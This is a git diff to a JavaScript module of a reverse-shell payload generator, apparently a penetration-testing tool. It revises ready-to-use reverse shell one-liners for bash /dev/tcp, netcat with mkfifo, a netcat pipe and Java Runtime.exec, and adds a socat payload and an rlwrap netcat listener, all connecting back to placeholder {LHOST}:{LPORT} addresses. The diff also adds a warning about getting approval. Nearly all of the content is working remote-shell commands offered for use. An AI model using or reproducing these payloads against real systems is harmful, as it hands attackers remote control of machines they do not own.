@@ -1,5 +1,7 @@
-// Reverse Shell Generator - Educational tool for penetration testing
-// WARNING: For authorized testing and educational purposes only
+// Reverse shells back to the tester's own {LHOST}:{LPORT}. Payload names are saved in notes:
+// never rename or reuse one.
+
+export const REVERSE_SHELL_WARNING = 'Gives you a live, unencrypted shell on the target. Get explicit approval first, log what you run, and close it when done.'
 
 export const reverseShellPayloads = {
   bash: {
@@ -17,7 +19,7 @@ export const reverseShellPayloads = {
       },
       {
         name: 'Bash with heredoc',
-        code: 'bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1'
+        code: 'bash <<\'EOF\'\nbash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1\nEOF'
       }
     ]
   },
@@ -96,11 +98,22 @@ export const reverseShellPayloads = {
       },
       {
         name: 'Netcat mkfifo (Linux)',
-        code: 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc {LHOST} {LPORT} >/tmp/f'
+        code: 'f=$(mktemp -u);mkfifo "$f";cat "$f"|/bin/sh -i 2>&1|nc {LHOST} {LPORT} >"$f";rm "$f"'
       },
       {
         name: 'nc with pipe',
-        code: '/bin/sh | nc {LHOST} {LPORT}'
+        code: 'nc {LHOST} {LPORT} | /bin/sh  # runs what you type, but sends no output back'
+      }
+    ]
+  },
+  socat: {
+    name: 'Socat',
+    description: 'Full terminal, with tab completion and Ctrl+C. Use the socat listener.',
+    category: 'Utility',
+    payloads: [
+      {
+        name: 'Socat with a terminal',
+        code: "socat TCP:{LHOST}:{LPORT} EXEC:'bash -li',pty,stderr,setsid,sigint,sane"
       }
     ]
   },
@@ -111,7 +124,7 @@ export const reverseShellPayloads = {
     payloads: [
       {
         name: 'Java Runtime.exec',
-        code: 'r = Runtime.getRuntime(); p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/{LHOST}/{LPORT};cat <&5 | while read line; do \\$line 2>&5 >&5; done"] as String[]); p.waitFor();'
+        code: 'Runtime.getRuntime().exec(new String[]{"/bin/bash","-c","bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1"}).waitFor();'
       }
     ]
   },
@@ -160,10 +173,10 @@ export const listenerCommands = {
     description: 'Socat reverse shell listener',
     command: 'socat file:`tty`,raw,echo=0 TCP-LISTEN:{LPORT},reuseaddr'
   },
-  bash: {
-    name: 'Bash Listener',
-    description: 'Listen with bash',
-    command: 'bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1'
+  rlwrap: {
+    name: 'Netcat with command history',
+    description: 'Netcat through rlwrap, so the arrow keys work',
+    command: 'rlwrap nc -lvnp {LPORT}'
   }
 }
 
@@ -181,11 +194,10 @@ export const getPayloadsByCategory = (category) => {
   )
 }
 
+// A blank address or port keeps its placeholder.
 export const generatePayload = (template, lhost, lport) => {
-  if (!lhost || !lport) {
-    return template
-  }
-  return template
-    .replace(/{LHOST}/g, lhost)
-    .replace(/{LPORT}/g, lport)
+  let text = template
+  if (lhost) text = text.replaceAll('{LHOST}', () => lhost)
+  if (lport) text = text.replaceAll('{LPORT}', () => lport)
+  return text
 }
